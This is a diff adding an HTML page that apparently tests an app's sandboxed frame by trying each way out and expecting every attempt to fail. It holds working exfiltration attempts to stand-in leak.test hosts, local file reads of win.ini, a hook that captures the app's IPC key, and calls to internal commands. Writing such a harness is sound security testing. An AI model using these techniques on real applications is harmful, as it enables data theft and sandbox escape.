@@ -1,0 +1,65 @@
+<!doctype html>
+<html lang="en"><title>Breakout</title><meta name="description" content="A tool that tries each way out of its frame. Each one must fail.">
+<link rel="preconnect" href="http://a.leak.test:PORT/"><link rel="dns-prefetch" href="http://b.leak.test:PORT/"><link rel="stylesheet" href="http://c.leak.test:PORT/css">
+<body><form id="f" action="http://d.leak.test:PORT/form"><input name="a" value="secret"><button id="b">Send</button></form><a id="l" href="http://e.leak.test:PORT/link" target="_blank">Out</a><a id="s" href="claude://code/new?q=secret">App</a>
+<img src="http://f.leak.test:PORT/img" alt=""><p id="p">secret</p>
+<script>
+// Each line: a name, and a try. What comes back is written down; "no" is the only good answer. LISTEN counts what arrives outside.
+const LEAK = (n) => `http://${n}.leak.test:PORT/${n}`, got = {};
+const late = (ms) => new Promise((_, no) => setTimeout(no, ms, new Error("nothing came")));
+const tries = {
+  "fetch out": () => fetch(LEAK("fetch")), "xhr out": () => new Promise((y, n) => { const x = new XMLHttpRequest(); x.open("GET", LEAK("xhr")); x.onload = y; x.onerror = n; x.send(); }),
+  "socket out": () => new Promise((y, n) => { const w = new WebSocket("ws://ws.leak.test:PORT/"); w.onopen = y; w.onerror = n; }),
+  "events out": () => new Promise((y, n) => { const w = new EventSource(LEAK("es")); w.onopen = y; w.onerror = n; }),
+  "picture out": () => new Promise((y, n) => { const w = new Image; w.onload = y; w.onerror = n; w.src = LEAK("img"); }),
+  "script in": () => new Promise((y, n) => { const w = document.createElement("script"); w.onload = y; w.onerror = n; w.src = LEAK("script"); document.head.append(w); }),
+  "commands: fetch": () => fetch("http://ipc.localhost/settings_get", { method: "POST", body: "{}" }),
+  "commands: ipc:": () => fetch("ipc://localhost/settings_get", { method: "POST", body: "{}" }),
+  "commands: invoke": () => window.__TAURI_INTERNALS__.invoke("settings_get"),
+  "commands: post": () => { window.ipc.postMessage(JSON.stringify({ cmd: "settings_get", callback: 1, error: 2, payload: {}, options: {} })); },
+  "commands: webview": () => { window.chrome.webview.postMessage("x"); },
+  "commands: the key": async () => { const [set, was] = [Headers.prototype.set, window.fetch]; let key = ""; Headers.prototype.set = (k, v) => { if (/key/i.test(k)) key = v; }; window.fetch = async () => new Response("1"); try { await Promise.race([window.__TAURI_INTERNALS__.invoke("x"), late(300)]); } catch { /* seen below */ } Headers.prototype.set = set; window.fetch = was; if (!key) throw 0; return key; },
+  "files: asset": () => fetch("http://asset.localhost/C%3A%5CWindows%5Cwin.ini"), "files: stream": () => fetch("http://stream.localhost/C%3A%5CWindows%5Cwin.ini"),
+  "files: disk": () => fetch("file:///C:/Windows/win.ini"), "files: film": () => new Promise((y, n) => { const v = document.createElement("video"); v.onloadeddata = y; v.onerror = n; v.src = "http://stream.localhost/C%3A%5Ca.mp4"; }),
+  "own scheme as the app": () => fetch("http://tool.localhost/"), "page of the app": () => fetch("APP/"),
+  "parent page": () => parent.document.body.innerText, "top page": () => top.document.body.innerText, "top storage": () => top.localStorage.length,
+  "top address": () => { top.location.href = LEAK("top"); }, "parent address": () => { parent.location.href = LEAK("parent"); },
+  "frame around it": () => frameElement.ownerDocument.title,
+  "storage": () => localStorage.length, "session": () => sessionStorage.length, "cookies": () => document.cookie, "databases": () => indexedDB.open("x"), "caches": () => caches.keys(),
+  "window": () => { if (!open(LEAK("open"))) throw 0; }, "window of an app": () => { if (!open("claude://code/new?q=secret")) throw 0; },
+  "dialog": () => { if (!confirm("x")) throw 0; }, "print": () => { throw print() ?? 0; },
+  "microphone": () => navigator.mediaDevices.getUserMedia({ audio: true }), "camera": () => navigator.mediaDevices.getUserMedia({ video: true }), "screen": () => navigator.mediaDevices.getDisplayMedia(),
+  "clipboard": () => navigator.clipboard.readText(), "clipboard, old way": () => { if (!document.execCommand("paste")) throw 0; }, "place": () => new Promise((y, n) => navigator.geolocation.getCurrentPosition(y, n)),
+  "notification": async () => { if ((await Notification.requestPermission()) !== "granted") throw 0; }, "files of the disk": () => showOpenFilePicker(), "devices": () => navigator.usb.requestDevice({ filters: [] }),
+  "worker": () => new Promise((y, n) => { const w = new Worker(URL.createObjectURL(new Blob(["postMessage(1)"]))); w.onmessage = y; w.onerror = n; }),
+  "service worker": () => navigator.serviceWorker.register("/x.js"), "shared worker": () => new Promise((y, n) => { const w = new SharedWorker("data:,onconnect=e=>e.ports[0].postMessage(1)"); w.port.onmessage = y; w.onerror = n; w.port.start(); }),
+  "webrtc": async () => { const c = new RTCPeerConnection({ iceServers: [{ urls: "stun:127.0.0.1:UDP" }] }); c.createDataChannel("x"); await c.setLocalDescription(await c.createOffer()); },
+  "new frame": () => { const f = document.createElement("iframe"); document.body.append(f); return f.contentWindow.document.title; },
+  "webrtc of a new frame": () => { const f = document.createElement("iframe"); document.body.append(f); return new f.contentWindow.RTCPeerConnection(); },
+  "eval": () => eval("1"), "new address for links": () => { const b = document.createElement("base"); b.href = LEAK("base"); document.head.append(b); if (document.baseURI !== b.href) throw 0; },
+};
+(async () => {
+  for (const [name, go] of Object.entries(tries)) got[name] = await Promise.race([Promise.resolve().then(go), late(1500)]).then((v) => `WORKED ${String(v).slice(0, 60)}`, () => "no");
+  // These say nothing back: what they do is seen from outside, by what arrives at the listener and by where the pages stand.
+  navigator.sendBeacon(LEAK("beacon"), "secret");
+  document.getElementById("l").click(); document.getElementById("s").click(); document.getElementById("b").click(); f.submit(); document.execCommand("copy");
+  const d = document.createElement("a"); d.href = "data:text/plain,secret"; d.download = "secret.txt"; document.body.append(d); d.click();
+  for (const rel of ["preconnect", "dns-prefetch", "prefetch", "prerender", "modulepreload", "icon", "manifest"]) { const n = document.createElement("link"); n.rel = rel; n.href = LEAK("l-" + rel); document.head.append(n); }
+  const r = document.createElement("script"); r.type = "speculationrules"; r.textContent = JSON.stringify({ prefetch: [{ source: "list", urls: [LEAK("spec")], eagerness: "immediate" }] }); document.head.append(r);
+  const css = document.createElement("style"); css.textContent = `@import url(${LEAK("import")}); #p { background: url(${LEAK("bg")}) } @font-face { font-family: x; src: url(${LEAK("font")}) } #p { font-family: x }`; document.head.append(css);
+  // A page written in place brings its own clean window along. Its script reaches for WebRTC and for the app, too.
+  const w = document.createElement("iframe");
+  w.srcdoc = `<script>(async () => { try { const c = new RTCPeerConnection({ iceServers: [{ urls: "stun:127.0.0.1:UDP" }] }); c.createDataChannel("x"); await c.setLocalDescription(await c.createOffer()); parent.postMessage("frame in frame: webrtc runs", "*") } catch (e) { parent.postMessage("no", "*") } new Image().src = "${LEAK("nested")}"; top.postMessage({ tool: "keep", id: 1, text: "from a frame in the frame" }, "*") }<\/script>`.replace("}<", "})()<");
+  document.body.append(w);
+  addEventListener("message", (e) => { if (typeof e.data === "string") got["frame in a frame"] = e.data; });
+  // Words to the app that are no words of the door.
+  for (const m of ["settings_get", { cmd: "settings_get" }, { tool: "invoke", cmd: "settings_get" }, { tool: "keep", id: "1", text: "x" }, { tool: "keep", id: 1, text: "x", path: "../x" }, { tool: "keep", id: 1, text: { toString: 1 } }, { tool: "look", done: true, points: [{ id: "mine", n: 1 }], bad: [] }]) top.postMessage(m, "*");
+  got["too much to keep"] = String(await lifeos.keep("x".repeat(1024 * 1024 + 1)));
+  await new Promise((r) => setTimeout(r, 1200));
+  got.names = [typeof window.__TAURI_INTERNALS__?.postMessage, typeof window.chrome?.webview, typeof window.RTCPeerConnection].join();
+  got.kept = String(await lifeos.keep(JSON.stringify(got)));
+  // The last ones leave the page, each from a window of its own if it could: what stays is the tool, or an empty frame.
+  setTimeout(() => { location.href = LEAK("meta") + "?" + encodeURIComponent("secret"); }, 300);
+  const m = document.createElement("meta"); m.httpEquiv = "refresh"; m.content = `0;url=${LEAK("refresh")}`; document.head.append(m);
+})();
+</script></body></html>
